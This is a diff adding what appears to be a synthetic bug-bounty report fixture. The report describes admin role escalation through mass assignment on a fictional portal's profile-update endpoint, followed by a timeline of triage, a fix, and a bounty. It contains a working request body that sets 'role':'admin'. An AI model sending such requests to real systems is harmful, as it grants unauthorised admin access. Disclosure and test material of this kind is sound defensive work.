@@ -1,0 +1,43 @@
+id: BRM-257
+title: "Role escalation to admin via mass assignment on profile update (B2B portal)"
+vulnerability_information: |
+  Role escalation to admin via mass assignment on profile update (B2B portal).
+
+  ```
+  PUT {{base_url}}/api/Users/22
+  {"email":"me@bramble.example","role":"admin"}
+  ```
+
+  The response and the next login show `role: admin`; the admin pages load.
+
+  Severity: critical. Repro'd twice on fresh accounts.
+impact: |
+  Any customer can make themselves an administrator.
+timeline:
+  - after: 45m
+    by: team
+    do: comment
+    message: Thanks for the clear write-up. Reproducing.
+  - after: 6h
+    by: team
+    do: comment
+    internal: true
+    message: "Valid, critical. Owner: storefront team."
+  - after: 20m
+    by: team
+    do: state
+    state: triaged
+    message: "Triaged; the fix is being worked on."
+  - after: 10m
+    by: team
+    do: severity
+    rating: critical
+  - after: 12d
+    by: team
+    do: state
+    state: resolved
+    message: "User updates now allowlist fields; role is not writable through this endpoint."
+  - after: 1h
+    by: team
+    do: bounty
+    amount: 3000
